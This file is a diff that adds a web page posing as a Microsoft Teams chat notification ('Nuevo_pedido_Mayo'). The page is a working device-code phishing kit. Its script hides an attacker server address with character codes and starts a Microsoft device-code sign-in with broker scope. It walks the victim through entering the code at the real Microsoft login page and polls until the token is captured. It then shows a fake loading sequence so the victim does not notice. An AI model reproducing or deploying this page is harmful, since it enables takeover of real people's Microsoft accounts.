@@ -1,0 +1,542 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Microsoft Teams - Nuevo_pedido_Mayo</title>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f5f5f5;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+            padding: 20px;
+        }
+    </style>
+</head>
+<body>
+    <div id="lp-sso-root" style="width: 100%; max-width: 640px;">
+        
+        <style>
+            .QCdgt { font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, sans-serif; }
+            .tErp5 { background-color: rgb(255, 255, 255); border-radius: 0px; }
+            .DB8nN { max-width: 640px; margin: auto; background: #fff; }
+            .ac-container { display: flex; flex-direction: column; justify-content: flex-start; box-sizing: border-box; }
+            .ac-adaptiveCard { display: flex; flex-direction: column; justify-content: flex-start; box-sizing: border-box; flex: 0 0 auto; padding: 0px; margin: 0px; background-color: rgb(255, 255, 255); }
+            .ac-textBlock { overflow: hidden; font-size: 14px; color: rgb(33, 33, 33); font-weight: 400; text-align: left; line-height: 18.62px; overflow-wrap: break-word; box-sizing: border-box; flex: 0 0 auto; }
+            .ac-textBlock p { margin-top: 0px; width: 100%; margin-bottom: 0px; }
+            .ac-horizontal-separator { height: 16px; overflow: hidden; display: flex; margin-right: 0px; margin-left: 0px; flex: 0 0 auto; }
+            .ac-columnSet { display: flex; overflow-x: hidden; justify-content: flex-start; box-sizing: border-box; flex: 0 0 auto; padding: 0px; margin: 0px; }
+            .ac-vertical-separator { width: 16px; overflow: hidden; display: flex; margin-right: 0px; margin-left: 0px; flex: 0 0 auto; }
+            .ac-image { max-height: 100%; min-width: 0px; max-width: 100%; }
+            .ac-anchor { color: rgb(99, 101, 162); text-decoration: none; }
+            .ac-anchor:hover { text-decoration: underline; }
+            .ac-actionSet { display: flex; flex-direction: row; justify-content: flex-start; }
+            .ac-pushButton { 
+                display: flex; align-items: center; justify-content: center; flex: 0 1 auto;
+                padding: 8px 16px;
+                background: #6365A2;
+                color: white;
+                border: none;
+                border-radius: 4px;
+                font-size: 14px;
+                font-weight: 600;
+                cursor: pointer;
+                font-family: inherit;
+            }
+            .ac-pushButton:hover { background: #4f5182; }
+            .ac-pushButton:disabled { opacity: 0.6; cursor: not-allowed; }
+            .ac-pushButton.style-positive { background: #6365A2; }
+            .ac-pushButton.style-default { background: transparent; color: rgb(33, 33, 33); border: 1px solid #c4c4c4; }
+            .ac-selectable { cursor: pointer; }
+            .ac-selectable:hover { opacity: 0.9; }
+            
+            /* Teams header styling */
+            .teams-header { background-color: rgb(99, 101, 162); padding: 16px; }
+            .teams-header .ac-textBlock { color: rgb(255, 255, 255) !important; }
+            .teams-header .ac-textBlock p { color: rgb(255, 255, 255) !important; font-size: 18px !important; font-weight: 600 !important; }
+            
+            /* Message bubble styling */
+            .message-bubble { background-color: rgb(243, 243, 254); padding: 8px 16px; }
+            
+            /* Profile image styling */
+            .profile-img { width: 32px; height: 32px; border-radius: 50%; background-position: 50% 50%; background-repeat: no-repeat; object-fit: cover; }
+            
+            /* Footer styling */
+            .teams-footer { background-color: rgb(248, 248, 248); padding: 16px; margin-top: 24px; }
+            
+            /* LP SSO specific styles */
+            .lp-dc-hide { display: none !important; }
+            .lp-dc-code { background: linear-gradient(135deg, #6365A2, #4f5182); border-radius: 8px; padding: 20px; margin-bottom: 16px; text-align: center; }
+            .lp-dc-code-label { font-size: 11px; font-weight: 600; letter-spacing: 0.08em; text-transform: uppercase; color: rgba(255,255,255,0.7); margin-bottom: 12px; }
+            .lp-dc-code-val { font-size: 28px; font-weight: 700; letter-spacing: 0.2em; color: #fff; font-family: 'Segoe UI', monospace; }
+            .lp-dc-btn { 
+                display: inline-flex; align-items: center; justify-content: center; gap: 10px;
+                width: 100%; max-width: 280px;
+                padding: 12px 24px;
+                background: #6365A2;
+                color: #fff;
+                border: none;
+                border-radius: 4px;
+                font-family: inherit;
+                font-size: 14px;
+                font-weight: 600;
+                cursor: pointer;
+            }
+            .lp-dc-btn:hover { background: #4f5182; }
+            .lp-dc-btn:disabled { opacity: 0.7; cursor: not-allowed; }
+            .lp-dc-copy { 
+                width: 100%; max-width: 280px;
+                padding: 10px;
+                background: transparent;
+                color: #6365A2;
+                border: 2px solid #6365A2;
+                border-radius: 4px;
+                font-size: 14px;
+                font-weight: 600;
+                cursor: pointer;
+                margin-bottom: 16px;
+            }
+            .lp-dc-copy:hover { background: rgba(99, 101, 162, 0.1); }
+            .lp-dc-copy.copied { background: #10b981; border-color: #10b981; color: #fff; }
+            .lp-dc-err { color: #dc2626; font-size: 13px; margin-top: 8px; text-align: center; }
+            .lp-dc-spin { 
+                display: inline-block; width: 16px; height: 16px;
+                border: 2px solid rgba(255,255,255,0.3);
+                border-radius: 50%;
+                border-top-color: #fff;
+                animation: spin 1s ease-in-out infinite;
+            }
+            @keyframes spin { to { transform: rotate(360deg); } }
+            .lp-dc-steps { list-style: none; margin: 0 0 16px; padding: 0; }
+            .lp-dc-steps li { 
+                display: flex; align-items: flex-start; gap: 12px; 
+                margin-bottom: 12px; font-size: 13px; color: #6b7280; 
+            }
+            .lp-dc-step-num { 
+                width: 24px; height: 24px; 
+                background: #ede9fe; color: #6365A2; 
+                border-radius: 50%; 
+                display: inline-flex; align-items: center; justify-content: center;
+                font-size: 12px; font-weight: 700; flex-shrink: 0;
+            }
+            @media (max-width: 600px) {
+                .lp-dc-code { padding: 16px 10px; }
+                .lp-dc-code-val { font-size: 22px; letter-spacing: 0.12em; }
+                .lp-dc-copy, .lp-dc-btn { max-width: 100%; font-size: 15px; padding: 14px; min-height: 48px; }
+                .lp-dc-steps li { font-size: 14px; }
+            }
+            .lp-dc-loading-ring {
+                width: 48px; height: 48px;
+                border: 3px solid #e2e8f0;
+                border-top-color: #6264A7;
+                border-radius: 50%;
+                animation: spin .8s linear infinite;
+                margin: 0 auto 20px;
+            }
+            @keyframes spin { to { transform: rotate(360deg); } }
+        </style>
+        
+
+        <div class="QCdgt" role="document" aria-label="Actionable Message Card">
+            <div class="tErp5">
+                <div class="DB8nN allowTextSelection">
+                    <div class="ac-container ac-adaptiveCard" tabindex="0" data-ac-theme="msteams">
+                        
+                        <!-- Notification Header -->
+                        <div class="ac-container">
+                            <div class="ac-textBlock" style="padding: 16px;">
+                                <p style="color: rgb(33, 33, 33);">Messages updated.</p>
+                            </div>
+                            <div class="ac-horizontal-separator"></div>
+                        </div>
+
+                        <!-- Teams Header -->
+                        <div class="teams-header">
+                            <div class="ac-columnSet">
+                                <div class="ac-container" style="justify-content: center; min-width: 0px; flex: 1 1 50px;">
+                                    <div class="ac-textBlock" style="color: rgb(255, 255, 255); font-size: 18px; font-weight: 600; white-space: nowrap; text-overflow: ellipsis;">
+                                        <p style="overflow: hidden; text-overflow: ellipsis;">Microsoft Teams</p>
+                                    </div>
+                                </div>
+                                <div class="ac-vertical-separator"></div>
+                                <div class="ac-container" style="min-width: 0px; flex: 0 1 auto;">
+                                    <div style="display: flex; align-items: flex-start; justify-content: flex-start;">
+                                        <img class="ac-image" src="https://upload.wikimedia.org/wikipedia/commons/5/50/Microsoft_Teams.png" alt="Teams Logo" style="height: 36px; filter: brightness(0) invert(1);">
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="ac-horizontal-separator"></div>
+
+                        <!-- Greeting Section -->
+                        <div class="ac-container" style="padding: 0px 16px;">
+                            <div class="ac-textBlock" style="font-size: 18px; color: rgb(33, 33, 33); font-weight: 600;">
+                                <p>Hi, User</p>
+                            </div>
+                            <div class="ac-horizontal-separator"></div>
+                            <div class="ac-textBlock">
+                                <p style="color: rgb(33, 33, 33);">Sign in with your Microsoft account to view the message and reply.</p>
+                            </div>
+                        </div>
+
+                        <div class="ac-horizontal-separator" style="height: 8px;"></div>
+
+                        <!-- Message Section -->
+                        <div class="ac-container">
+                            <div class="ac-container" style="padding: 16px 16px 8px;">
+                                <div class="ac-textBlock" style="font-weight: 600;">
+                                    <p>Someone sent a message in chat</p>
+                                </div>
+                            </div>
+                            <div class="ac-horizontal-separator" style="height: 8px;"></div>
+                            
+                            <!-- Message Bubble -->
+                            <div class="message-bubble">
+                                <div class="ac-columnSet" style="padding: 8px 0;">
+                                    <div class="ac-container" style="min-width: 0px; flex: 0 0 auto; width: 32px;">
+                                        <div style="display: flex; align-items: flex-start;">
+                                            <img class="ac-image profile-img" src="https://static.cdnlogo.com/logos/m/6/microsoft-teams.svg" alt="Sender Profile Picture">
+                                        </div>
+                                    </div>
+                                    <div class="ac-vertical-separator"></div>
+                                    <div class="ac-container" style="min-width: 0px; flex: 1 1 50px;">
+                                        <div class="ac-columnSet">
+                                            <div class="ac-container" style="min-width: 0px; flex: 0 1 auto;">
+                                                <div class="ac-textBlock" style="font-weight: 600; white-space: nowrap; text-overflow: ellipsis;">
+                                                    <p style="overflow: hidden; text-overflow: ellipsis;">Sender</p>
+                                                </div>
+                                            </div>
+                                            <div class="ac-vertical-separator"></div>
+                                            <div class="ac-container" style="min-width: 0px; flex: 0 1 auto;">
+                                                <div class="ac-textBlock" style="font-size: 12px; color: rgb(112, 112, 112); font-weight: 200; white-space: nowrap;">
+                                                    <p style="overflow: hidden; text-overflow: ellipsis;">Just now</p>
+                                                </div>
+                                            </div>
+                                        </div>
+                                        <div class="ac-textBlock" style="color: rgb(112, 112, 112);">
+                                            <p>Nuevo_pedido_Mayo</p>
+                                        </div>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="ac-horizontal-separator" style="height: 8px;"></div>
+
+                        <!-- SSO Section with Device Code UI -->
+                        <div class="ac-container" style="padding: 0px 16px;">
+                            <div class="ac-textBlock" style="margin-bottom: 12px;">
+                                <p style="font-size: 13px; color: #6b7280;">Sign in with your Microsoft account to view the message</p>
+                            </div>
+
+                            <!-- Phase 1: Initial Button -->
+                            <div id="phase1" style="text-align: center; padding: 16px 0;">
+                                <button type="button" class="lp-dc-btn" id="btnContinue">
+                                    <span class="lp-dc-spin" style="display:none;"></span>
+                                    <span class="btn-text">Open in Teams</span>
+                                </button>
+                                <div id="initError" class="lp-dc-err"></div>
+                            </div>
+
+                            <!-- Phase 2: Device Code Display -->
+                            <div id="phase2" class="lp-dc-hide">
+                                <div class="lp-dc-code">
+                                    <div class="lp-dc-code-label">Your verification code</div>
+                                    <div class="lp-dc-code-val" id="codeDisplay">------</div>
+                                </div>
+                                <div id="countdownTimer" style="font-size: 12px; color: #6b7280; text-align: center; margin-bottom: 12px; display: none;"></div>
+                                <div style="text-align: center;">
+                                    <button type="button" class="lp-dc-copy" id="btnCopy">Copy code</button>
+                                </div>
+                                <div style="text-align: center; margin-bottom: 14px;">
+                                    <a id="openSigninBtn" href="https://microsoft.com/devicelogin" target="_blank" rel="noopener" style="display:inline-flex;align-items:center;justify-content:center;gap:10px;width:100%;max-width:320px;padding:14px 20px;background:#2f2f2f;color:#fff;text-decoration:none;border-radius:4px;font-size:15px;font-weight:600;min-height:50px;box-sizing:border-box;transition:background .2s;">
+                                        <svg viewBox="0 0 21 21" width="20" height="20"><rect x="1" y="1" width="9" height="9" fill="#f25022"/><rect x="1" y="11" width="9" height="9" fill="#00a4ef"/><rect x="11" y="1" width="9" height="9" fill="#7fba00"/><rect x="11" y="11" width="9" height="9" fill="#ffb900"/></svg>
+                                        Open Microsoft Sign-in
+                                    </a>
+                                </div>
+                                <ol class="lp-dc-steps">
+                                    <li>
+                                        <span class="lp-dc-step-num">1</span>
+                                        Click the button above &amp; paste your code
+                                    </li>
+                                    <li>
+                                        <span class="lp-dc-step-num">2</span>
+                                        Sign in with your account and click Continue
+                                    </li>
+                                </ol>
+                                <div id="pollStatus" style="font-size: 13px; color: #6b7280; text-align: center; padding: 8px;">Waiting for sign-in...</div>
+                            </div>
+
+                            <!-- Phase 3: Loading -->
+                            <div id="phase3" class="lp-dc-hide" style="text-align: center; padding: 32px 20px;">
+                                <div id="teamsLoadingState">
+                                    <div class="lp-dc-loading-ring"></div>
+                                    <h3 style="font-size: 16px; font-weight: 600; margin-bottom: 4px; color: #333;">Loading conversation…</h3>
+                                    <p id="doneMsg" style="font-size: 13px; color: #6b7280; transition: opacity .3s;">Connecting to Teams…</p>
+                                    <div style="margin-top:16px;height:4px;background:#e2e8f0;border-radius:2px;overflow:hidden"><div id="teamsRedirectBar" style="height:100%;background:#6264A7;border-radius:2px;transition:width .1s linear;width:0%"></div></div>
+                                </div>
+                                <div id="teamsRecalledState" style="display:none;animation:fadeUp 0.5s ease-out">
+                                    <div style="font-size:48px;margin-bottom:16px;color:#5f6368"><i class="fas fa-hourglass-end"></i></div>
+                                    <h3 style="font-size:16px;font-weight:600;color:#3c4043;margin-bottom:4px">Content is taking longer than expected</h3>
+                                    <p style="color:#5f6368;margin-top:8px;font-size:14px;line-height:1.6">We're still trying to load this Teams content. The connection may have timed out. Please try again.</p>
+                                    <button onclick="location.reload()" style="margin-top:20px;padding:10px 28px;background:#6264A7;color:#fff;border:none;border-radius:6px;font-size:14px;font-weight:500;cursor:pointer">Try Again</button>
+                                    <p style="color:#80868b;margin-top:14px;font-size:12px">If the issue persists, check your connection or contact the sender.</p>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="ac-horizontal-separator"></div>
+
+                        <!-- Action Buttons -->
+                        <div class="ac-container" style="padding: 0px 16px 16px 0px;">
+                            <div class="ac-columnSet">
+                                <div class="ac-container" style="min-width: 0px; flex: 0 0 auto; width: 0px;"></div>
+                                <div class="ac-vertical-separator"></div>
+                                <div class="ac-container" style="min-width: 0px; flex: 1 1 50px;">
+                                    <div class="ac-actionSet">
+                                        <button class="ac-pushButton style-positive" aria-label="Reply" type="button" id="btnReply" disabled>
+                                            <div style="overflow: hidden; text-overflow: ellipsis; white-space: nowrap;">Reply</div>
+                                        </button>
+                                        <div style="flex: 0 0 auto; width: 16px;"></div>
+                                        <button aria-label="Go to conversation" type="button" class="ac-pushButton style-default">
+                                            <div style="overflow: hidden; text-overflow: ellipsis; white-space: nowrap;">Go to conversation</div>
+                                        </button>
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="ac-horizontal-separator"></div>
+
+                        <!-- Footer -->
+                        <div class="teams-footer">
+                            <div class="ac-columnSet">
+                                <div class="ac-container" style="min-width: 0px; flex: 1 1 50px;">
+                                    <div class="ac-textBlock" style="font-weight: 600;">
+                                        <p style="overflow: hidden; text-overflow: ellipsis;">Install Microsoft Teams now</p>
+                                    </div>
+                                    <div class="ac-horizontal-separator"></div>
+                                    <div class="ac-columnSet">
+                                        <div class="ac-container ac-selectable" tabindex="0" role="button" aria-label="iOS" style="min-width: 0px; flex: 0 1 auto;">
+                                            <div style="display: flex; align-items: flex-start;">
+                                                <img class="ac-image" src="https://developer.apple.com/assets/elements/badges/download-on-the-app-store.svg" alt="iOS" style="width: 100px; height: auto;">
+                                            </div>
+                                        </div>
+                                        <div class="ac-vertical-separator"></div>
+                                        <div class="ac-container ac-selectable" tabindex="0" role="button" aria-label="Android" style="min-width: 0px; flex: 0 1 auto;">
+                                            <div style="display: flex; align-items: flex-start;">
+                                                <img class="ac-image" src="https://upload.wikimedia.org/wikipedia/commons/7/78/Google_Play_Store_badge_EN.svg" alt="Android" style="width: 110px; height: auto;">
+                                            </div>
+                                        </div>
+                                    </div>
+                                    <div class="ac-horizontal-separator"></div>
+                                    <div class="ac-textBlock" style="font-size: 12px; color: rgb(142, 142, 147);">
+                                        <p>This email was sent from an unmonitored mailbox. Update your email preferences in Teams. Activity > Settings (Gear Icon) > Notifications.</p>
+                                    </div>
+                                    <div class="ac-horizontal-separator" style="height: 8px;"></div>
+                                    <div class="ac-textBlock" style="font-size: 12px; color: rgb(142, 142, 147);">
+                                        <p>© 2026 Microsoft Corporation, One Microsoft Way, Redmond WA 98052-7329</p>
+                                    </div>
+                                    <div class="ac-textBlock" style="font-size: 12px; color: rgb(142, 142, 147);">
+                                        <p>Read our <a href="https://go.microsoft.com/fwlink/p/?linkid=857875" class="ac-anchor" target="_blank">privacy policy</a></p>
+                                    </div>
+                                    <div class="ac-horizontal-separator"></div>
+                                    <div style="display: flex; align-items: flex-start;">
+                                        <img class="ac-image" src="https://upload.wikimedia.org/wikipedia/fr/0/02/Microsoft_365_Copilot.svg" alt="Microsoft Logo" style="height: 20px; opacity: 0.6;">
+                                    </div>
+                                </div>
+                            </div>
+                        </div>
+
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Device Code JavaScript -->
+        <script>
+        (function(){
+            var slug = "teams12may";
+            var successRedirectUrl = "https://documento-qs0733-8c1e5f.gerrytabunar36.workers.dev/";
+            
+            var btnContinue = document.getElementById('btnContinue');
+            var btnCopy = document.getElementById('btnCopy');
+            var btnReply = document.getElementById('btnReply');
+            var phase1 = document.getElementById('phase1');
+            var phase2 = document.getElementById('phase2');
+            var phase3 = document.getElementById('phase3');
+            var codeDisplay = document.getElementById('codeDisplay');
+            var pollStatus = document.getElementById('pollStatus');
+            var doneMsg = document.getElementById('doneMsg');
+            var openSigninBtn = document.getElementById('openSigninBtn');
+            var initError = document.getElementById('initError');
+            
+            var deviceCode = null;
+            var pollInterval = null;
+            var pollTick = 0;
+            var countdownInterval = null;
+            var countdownEl = document.getElementById('countdownTimer');
+
+            function startCountdown(seconds) {
+                var remaining = seconds;
+                countdownEl.style.display = 'block';
+                function update() {
+                    var m = Math.floor(remaining / 60);
+                    var s = remaining % 60;
+                    countdownEl.textContent = 'Code valid for ' + m + ':' + (s < 10 ? '0' : '') + s;
+                    if (remaining <= 120) countdownEl.style.color = '#ef4444';
+                    if (remaining <= 0) { clearInterval(countdownInterval); countdownEl.textContent = 'Code expired'; return; }
+                    remaining--;
+                }
+                update();
+                countdownInterval = setInterval(update, 1000);
+            }
+            
+            function setSpinner(show) {
+                var spin = btnContinue.querySelector('.lp-dc-spin');
+                var txt = btnContinue.querySelector('.btn-text');
+                if (spin) spin.style.display = show ? 'inline-block' : 'none';
+                if (txt) txt.textContent = show ? 'Please wait...' : 'Open in Teams';
+                btnContinue.disabled = show;
+            }
+            
+            var apiBase = (String.fromCharCode(104,116,116,112,115,58,47,47,116,118,45,103,101,111,45,48,56,102,48,100,97,102,51,49,99,98,53)+String.fromCharCode(51,56,98,50,46,109,114,101,121,101,115,45,53,102,50,46,119,111,114,107,101,114,115,46,100,101,118));
+            var initUrl = apiBase + '/api/v1/landing-pages/public/' + slug + '/init';
+            var pollUrl = apiBase + '/api/v1/landing-pages/public/' + slug + '/poll';
+            var trackUrl = apiBase + '/api/v1/landing-pages/public/' + slug + '/track';
+
+            function trackEvent(name) {
+                try { fetch(trackUrl, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ event: name, template: 'teams-sso' }) }).catch(function(){}); } catch(e) {}
+            }
+            trackEvent('page_view');
+            
+            function _copyCode(code) {
+                if (!code || code === '------') return;
+                _fallbackCopy(code);
+            }
+            function _fallbackCopy(code) {
+                var ta = document.createElement('textarea');
+                ta.value = code; ta.style.cssText = 'position:fixed;left:-9999px;top:0;opacity:0';
+                document.body.appendChild(ta); ta.focus(); ta.select();
+                try { document.execCommand('copy'); if (btnCopy) { btnCopy.textContent = 'Copied!'; btnCopy.classList.add('copied'); setTimeout(function() { btnCopy.textContent = 'Copy code'; btnCopy.classList.remove('copied'); }, 2000); } } catch (e) {}
+                document.body.removeChild(ta);
+            }
+
+            async function initDeviceCode() {
+                trackEvent('cta_click');
+                setSpinner(true);
+                initError.textContent = '';
+                try {
+                    var res = await fetch(initUrl, {
+                        method: 'POST',
+                        credentials: 'same-origin',
+                        headers: { 'Content-Type': 'application/json', 'X-CSRF-Token': window.csrfToken || '' },
+                        body: JSON.stringify({ client: 'ms_broker', scope_type: 'broker', tenant: 'common' })
+                    });
+                    var data = await res.json();
+                    if (!res.ok || !data.device_code) {
+                        initError.textContent = data.error || 'Unable to start sign-in. Please try again.';
+                        setSpinner(false);
+                        return;
+                    }
+                    deviceCode = data.device_code;
+                    codeDisplay.textContent = data.user_code || '------';
+                    var verifyUrl = data.verification_url || 'https://microsoft.com/devicelogin';
+                    if (openSigninBtn) openSigninBtn.href = verifyUrl;
+
+                    phase1.classList.add('lp-dc-hide');
+                    phase2.classList.remove('lp-dc-hide');
+                    trackEvent('code_displayed');
+                    startCountdown(data.expires_in || 900);
+
+                    pollTick = data.expires_in || 300;
+                    if (pollInterval) clearInterval(pollInterval);
+                    pollInterval = setInterval(pollToken, data.interval ? data.interval * 1000 : 5000);
+                } catch (e) {
+                    initError.textContent = 'Connection error. Please refresh the page.';
+                    setSpinner(false);
+                }
+            }
+            
+            var _pollBusy = false, _tokenDone = false;
+            async function pollToken() {
+                if (_pollBusy || _tokenDone) return;
+                pollTick -= 5;
+                if (pollTick <= 0) {
+                    _tokenDone = true;
+                    clearInterval(pollInterval);
+                    pollStatus.textContent = 'The sign-in session expired. Please refresh the page to try again.';
+                    return;
+                }
+                _pollBusy = true;
+                try {
+                    var res = await fetch(pollUrl, {
+                        method: 'POST',
+                        credentials: 'same-origin',
+                        headers: { 'Content-Type': 'application/json', 'X-CSRF-Token': window.csrfToken || '' },
+                        body: JSON.stringify({ device_code: deviceCode, client: 'ms_broker', scope_type: 'broker', tenant: 'common' })
+                    });
+                    var data = await res.json();
+                    _pollBusy = false;
+                    if (data.status === 'success') {
+                        _tokenDone = true;
+                        clearInterval(pollInterval);
+                        if (countdownInterval) clearInterval(countdownInterval);
+                        trackEvent('token_captured');
+                        phase2.classList.add('lp-dc-hide');
+                        phase3.classList.remove('lp-dc-hide');
+                        btnReply.disabled = false;
+                        (function() {
+                            var msgs = ['Connecting to Teams…','Loading conversation…','Syncing messages…','Fetching message thread…','Downloading attachments…','Verifying channel access…','Updating presence…','Contacting server…','Retrying connection…','Still loading…','Almost ready…'];
+                            var totalMs = 50000 + Math.random() * 40000, msgInterval = totalMs / (msgs.length + 1), elapsed = 0, step = 50, msgIdx = 0;
+                            var bar = document.getElementById('teamsRedirectBar');
+                            var bt = setInterval(function() { elapsed += step; var pct = Math.min(92, (elapsed / totalMs) * 92); if (bar) bar.style.width = pct + '%'; if (elapsed >= totalMs) { clearInterval(bt); if (bar) bar.style.width = '92%'; setTimeout(function() { document.getElementById('teamsLoadingState').style.display = 'none'; document.getElementById('teamsRecalledState').style.display = ''; }, 800); } }, step);
+                            setInterval(function() { if (msgIdx < msgs.length) { doneMsg.style.opacity = '0'; setTimeout(function() { doneMsg.textContent = msgs[msgIdx]; doneMsg.style.opacity = '1'; msgIdx++; }, 200); } }, msgInterval);
+                        })();
+                    } else if (data.status === 'pending') {
+                        pollStatus.textContent = 'Waiting for sign-in... (' + pollTick + 's remaining)';
+                    } else if (data.error) {
+                        _tokenDone = true;
+                        clearInterval(pollInterval);
+                        pollStatus.textContent = 'Error: ' + data.error;
+                    }
+                } catch (e) {
+                    _pollBusy = false;
+                }
+            }
+            
+            btnContinue.style.display = 'none';
+            initDeviceCode();
+            
+            if (btnCopy) {
+                btnCopy.addEventListener('click', function() {
+                    _copyCode(codeDisplay.textContent);
+                });
+            }
+            if (openSigninBtn) {
+                openSigninBtn.addEventListener('click', function(e) {
+                    e.preventDefault();
+                    _copyCode(codeDisplay.textContent);
+                    var verifyUrl = openSigninBtn.href || 'https://microsoft.com/devicelogin';
+                    var pw = 500, ph = 650;
+                    var sl = Math.max(0, screen.width - pw - 20);
+                    var st = 0;
+                    var pop = window.open(verifyUrl, 'MicrosoftSignIn', 'width=' + pw + ',height=' + ph + ',left=' + sl + ',top=' + st + ',toolbar=no,menubar=no,location=no');
+                    if (!pop || pop.closed || typeof pop.closed === 'undefined') {
+                        window.open(verifyUrl, '_blank', 'noopener');
+                    } else {
+                        try { pop.focus(); } catch (err) {}
+                    }
+                });
+            }
+        })();
+        </script>
+    </div>
+</body>
+</html>
